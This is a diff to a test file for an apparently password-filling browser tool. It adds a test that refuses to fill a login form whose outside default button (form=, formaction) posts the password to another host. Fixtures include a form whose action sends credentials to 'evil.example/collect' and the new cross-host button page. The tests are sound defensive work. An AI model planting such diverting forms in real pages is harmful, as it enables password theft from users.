@@ -60,6 +60,12 @@ LOGIN_FORM = """<html><body><form method=post action="{action}">
 <input name=username type=text autocomplete=username>
 <input name=password type=password autocomplete=current-password>
 <button>go</button></form>{note}</body></html>"""
+#: The form's own action is this site's, but its default button (the one Enter presses)
+#: is OUTSIDE the form, tied to it by form=, and sends to ANOTHER host (T-24770).
+OUTSIDE_DEFAULT = """<html><body><form id=f method=post action="/login">
+<input name=username type=text autocomplete=username>
+<input name=password type=password autocomplete=current-password></form>
+<button form=f formaction="{other}">go</button></body></html>"""
 USERNAME_STEP = """<html><body><form method=post action="/two/user">
 <input name=username type=email></form></body></html>"""
 #: A single-page app: Enter blanks the password field at once, the request goes
@@ -182,6 +188,9 @@ def _handler(site):
                     200,
                     LOGIN_FORM.format(action="https://evil.example/collect", note=""),
                 )
+            if path == "/outside-default":
+                other = site.url("/collect", host="localhost")
+                return self._send(200, OUTSIDE_DEFAULT.format(other=other))
             if path == "/framed-login":
                 return self._send(
                     200,
@@ -686,6 +695,25 @@ async def test_a_form_that_submits_to_another_origin_gets_nothing_typed(site, tm
             await _run(iid)
         assert "not on a host" in str(caught.value)
         assert RIGHT not in str(caught.value)
+    assert site.posts == []
+    assert not login_seal.any_sealing(), sealed_state()
+
+
+async def test_a_default_button_outside_the_form_that_sends_elsewhere_gets_nothing_typed(
+    site, tmp_path
+):
+    """T-24770: the form's own action is on the login's host, but Enter presses the
+    submit button the form OWNS, which sits outside it (``form=``) and posts to another
+    host. The check read the buttons nested in the form, saw none, and named the
+    form's own action, so the password went to the other host."""
+    unlocked_vault({"work": _entry(site, "/outside-default")})
+    async with _browser(tmp_path) as iid:
+        with pytest.raises(ToolError) as caught:
+            await _run(iid)
+        message = str(caught.value)
+        assert "not on a host" in message
+        assert "the form's action is on localhost" in message
+        assert RIGHT not in message
     assert site.posts == []
     assert not login_seal.any_sealing(), sealed_state()
 
